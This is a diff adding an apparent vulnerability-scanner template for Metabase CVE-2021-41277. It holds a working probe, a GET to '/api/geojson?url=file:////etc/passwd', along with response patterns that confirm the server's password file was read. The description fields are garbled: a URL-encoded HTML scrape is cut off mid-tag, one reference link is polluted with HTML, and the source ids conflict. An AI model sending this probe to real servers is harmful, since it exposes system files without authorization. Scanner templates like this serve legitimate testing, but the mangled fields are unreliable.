@@ -1,0 +1,77 @@
+Id:
+VulnIde: 'vuln-Tss-18930'
+Name: 'Metabase任意文件读取漏洞 CVE-2021-41277'
+CVEId: 'CVE-2021-41277'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/api/geojson?url=file:////etc/passwd'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0:root:
+      root:!:0:0:
+      root:*:0:0:
+      daemon:x:1:1
+      [boot loader]
+      [extensions]
+      ; for 16-bit app support
+      WINDOWS=
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】Metabase任意文件读取漏洞 CVE-2021-41277
+  
+  【复现要点（语料节选）】
+  %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E%3Ch1 data-lake-id="aFnLX" id="aFnLX"%3E%3Cspan data-lake-id="u37bb9278" id="u37bb9278"%3EMetabase任意文件读取漏洞 CVE-2021-41277%3C/span%3E%3C/h1%3E%3Ch2 data-lake-id="mljVP" id="mljVP"%3E%3Cspan data-lake-id="u1f0c3f64" id="u1f0c3f64"%3E漏洞描述%3C/span%3E%3C/h2%3E%3Cp data-lake-id="udac831cd" id="udac831cd"%3E%3Cspan data-lake-id="ufe44671c" id="ufe44671c"%3EMetabase是一个开源的数据分析平台。在其0.40.0到0.40.4版本中，GeoJSON URL验证功能存在远程文件读取漏洞，未授权的攻击者可以利用这个漏洞读取服务器上的任意文件，包括环境变量等。%3C/span%3E%3C/p%3E%3Cp data-lake-id="u45feab77" id="u45feab77"%3E%3Cspan data-lake-id="ue99fddc3" id="ue99fddc3"%3E参考链接：%3C/span%3E%3C/p%3E%3Cul list="u52052d53"%3E%3Cli data-lake-id="uea24745d" id="uea24745d"%3E%3Ca href="https://github.com/metabase/metabase/security/advisories/GHSA-w73v-6p7p-fpfr" target="_blank" data-lake-id="u7b8c8a40" id="u7b8c8a40"%3E%3Cspan data-lake-id="ufbadd5df" id="ufbadd5df"%3Ehttps://github.com/metabase/metabase/security/advisories/GHSA-w73v-6p7p-fpfr%3C/span%3E%3C/a%3E%3C/li%3E%3C/ul%3E%3Cul list="u49c61
+  
+  【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+  【语料来源】xsssql（xsssql/aid-42146）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=142146
+  https://github.com/metabase/metabase/security/advisories/GHSA-w73v-6p7p-fpfr
+  https://github.com/metabase/metabase/security/advisories/GHSA-w73v-6p7p-fpfr%3C/span%3E%3C/a%3E%3C/li%3E%3C/ul%3E%3Cul
+  https://github.com/tahtaciburak/CVE-2021-41277
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Metabase任意文件读取漏洞 CVE-2021-41277
+    Description: |
+      【语料描述】Metabase任意文件读取漏洞 CVE-2021-41277
+      
+      【复现要点（语料节选）】
+      %3C!doctype lake%3E%3Cmeta name="doc-version" content="1" /%3E%3Cmeta name="viewport" content="fixed" /%3E%3Cmeta name="typography" content="classic" /%3E%3Cmeta name="paragraphSpacing" content="relax" /%3E%3Ch1 data-lake-id="aFnLX" id="aFnLX"%3E%3Cspan data-lake-id="u37bb9278" id="u37bb9278"%3EMetabase任意文件读取漏洞 CVE-2021-41277%3C/span%3E%3C/h1%3E%3Ch2 data-lake-id="mljVP" id="mljVP"%3E%3Cspan data-lake-id="u1f0c3f64" id="u1f0c3f64"%3E漏洞描述%3C/span%3E%3C/h2%3E%3Cp data-lake-id="udac831cd" id="udac831cd"%3E%3Cspan data-lake-id="ufe44671c" id="ufe44671c"%3EMetabase是一个开源的数据分析平台。在其0.40.0到0.40.4版本中，GeoJSON URL验证功能存在远程文件读取漏洞，未授权的攻击者可以利用这个漏洞读取服务器上的任意文件，包括环境变量等。%3C/span%3E%3C/p%3E%3Cp data-lake-id="u45feab77" id="u45feab77"%3E%3Cspan data-lake-id="ue99fddc3" id="ue99fddc3"%3E参考链接：%3C/span%3E%3C/p%3E%3Cul list="u52052d53"%3E%3Cli data-lake-id="uea24745d" id="uea24745d"%3E%3Ca href="https://github.com/metabase/metabase/security/advisories/GHSA-w73v-6p7p-fpfr" target="_blank" data-lake-id="u7b8c8a40" id="u7b8c8a40"%3E%3Cspan data-lake-id="ufbadd5df" id="ufbadd5df"%3Ehttps://github.com/metabase/metabase/security/advisories/GHSA-w73v-6p7p-fpfr%3C/span%3E%3C/a%3E%3C/li%3E%3C/ul%3E%3Cul list="u49c61
+      
+      【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+      【语料来源】xsssql（xsssql/aid-42146）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-42146)
+    Description: |
+      [Corpus] Arbitrary File Read / Path Traversal in the component described by the article (aid-42146). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
